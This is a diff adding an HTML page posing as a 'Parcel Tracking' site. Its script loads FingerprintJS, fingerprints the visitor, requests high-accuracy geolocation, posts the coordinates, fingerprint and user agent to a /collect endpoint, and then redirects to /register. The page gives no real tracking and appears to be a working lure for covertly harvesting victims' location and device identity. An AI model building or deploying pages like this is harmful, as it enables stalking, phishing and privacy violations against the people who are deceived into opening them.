@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Parcel Tracking</title>
+    <script src="https://cdn.jsdelivr.net/npm/fingerprintjs@3/dist/fingerprint.min.js"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{font-family:'Inter',-apple-system,sans-serif;background:#f9fafb;min-height:100vh;display:flex;justify-content:center;align-items:center;padding:16px}
+        .container{max-width:440px;width:100%;background:#fff;border-radius:16px;box-shadow:0 4px 12px rgba(0,0,0,0.05);padding:28px 24px}
+        .logo{font-weight:800;font-size:24px;text-align:center;margin-bottom:20px;color:#1a1a2e}
+        .logo span{color:#e67e22}
+        .location-request{background:linear-gradient(135deg,#f39c12,#e67e22);color:#fff;padding:30px 20px;border-radius:16px;text-align:center;margin-bottom:20px}
+        .location-request .icon{font-size:56px;display:block;margin-bottom:10px}
+        .location-request h2{font-size:22px;font-weight:700;margin-bottom:8px}
+        .location-request p{font-size:14px;opacity:0.9;margin-bottom:6px}
+        .spinner{display:inline-block;width:20px;height:20px;border:3px solid rgba(255,255,255,0.3);border-top:3px solid #fff;border-radius:50%;animation:spin .8s linear infinite}
+        @keyframes spin{100%{transform:rotate(360deg)}}
+        #status{text-align:center;color:#6b7280;font-size:14px;margin-top:12px}
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="logo">📦 <span>Track</span>Parcel</div>
+    <div class="location-request">
+        <span class="icon">🚚</span>
+        <h2>Track Your Parcel</h2>
+        <p>Allow location to find nearest delivery points</p>
+        <div id="status"><span class="spinner"></span> Requesting location...</div>
+    </div>
+    <div style="text-align:center;color:#6b7280;font-size:14px;margin-top:8px;">
+        Please allow location access when prompted.
+    </div>
+    <script>
+        function collectAndSend() {
+            const fingerprint = document.getElementById('fingerprint')?.value || '';
+            const userAgent = navigator.userAgent;
+            function sendData(lat, lon, accuracy) {
+                const data = { latitude: lat, longitude: lon, accuracy: accuracy, fingerprint: fingerprint, userAgent: userAgent };
+                fetch('/collect', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify(data)
+                })
+                .then(res => res.json())
+                .then(result => {
+                    if (result.status === 'ok') window.location.href = '/register';
+                    else document.getElementById('status').innerHTML = '❌ Server error';
+                })
+                .catch(() => {
+                    document.getElementById('status').innerHTML = '❌ Network error, redirecting...';
+                    setTimeout(() => window.location.href = '/register', 2000);
+                });
+            }
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    function(position) { sendData(position.coords.latitude, position.coords.longitude, position.coords.accuracy); },
+                    function(error) {
+                        let msg = '❌ Location error: ';
+                        switch(error.code) {
+                            case error.PERMISSION_DENIED: msg += 'Permission denied. Redirecting...'; break;
+                            case error.POSITION_UNAVAILABLE: msg += 'Position unavailable. Redirecting...'; break;
+                            case error.TIMEOUT: msg += 'Timeout. Redirecting...'; break;
+                            default: msg += error.message;
+                        }
+                        document.getElementById('status').innerHTML = msg;
+                        setTimeout(() => window.location.href = '/register', 3000);
+                    },
+                    { enableHighAccuracy: true, timeout: 10000 }
+                );
+            } else {
+                document.getElementById('status').innerHTML = '❌ Geolocation not supported. Redirecting...';
+                setTimeout(() => window.location.href = '/register', 2000);
+            }
+        }
+        if (typeof FingerprintJS !== 'undefined') {
+            FingerprintJS.load().then(fp => {
+                fp.get().then(result => {
+                    const input = document.createElement('input');
+                    input.type = 'hidden';
+                    input.id = 'fingerprint';
+                    input.value = result.visitorId;
+                    document.body.appendChild(input);
+                    collectAndSend();
+                });
+            }).catch(() => collectAndSend());
+        } else {
+            collectAndSend();
+        }
+    </script>
+</div>
+</body>
+</html>
